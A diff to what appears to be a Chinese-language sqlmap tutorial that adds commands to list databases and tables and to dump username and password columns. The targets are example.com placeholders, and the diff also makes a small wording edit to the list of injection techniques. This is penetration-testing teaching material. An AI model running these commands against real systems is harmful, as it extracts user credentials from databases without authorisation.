@@ -321,6 +321,11 @@ sqlmap -u "example.com" --cookie="SESSION=*"  # Cookie
 sqlmap -r "数据包.txt"
 
 sqlmap -u "example.com?id=1&page=1" -p id     # 指定扫描的参数
+
+# 数据dump
+sqlmap -u "example.com?id=1" --dbs  # 获取数据库名
+sqlmap -u "example.com?id=1" -D dbname --tables  # 获取表名
+sqlmap -u "example.com?id=1" -D dbname -T users -C username,password --dump
 ```
 
 GET和POST参数会被自动当作注入点；也可以用星号`*`指定注入位置，sqlmap会尝试将星号替换为payload。所有Request参数都可以注入，比如cookie，user-agent，其他header
@@ -331,7 +336,7 @@ GET和POST参数会被自动当作注入点；也可以用星号`*`指定注入�
 sqlmap -u "example.com" -p id --level=3 --risk=1
 ```
 
-**技术**：sqlmap支持BEUSTQ六种注入技术（布尔盲注、报错注入、Union注入、堆叠查询、时间盲注、嵌套查询）
+**技术**：支持BEUSTQ六种注入技术（布尔盲注、报错注入、Union注入、堆叠查询、时间盲注、嵌套查询）
 
 ```bash
 sqlmap -u "example.com?id=1" --technique=U
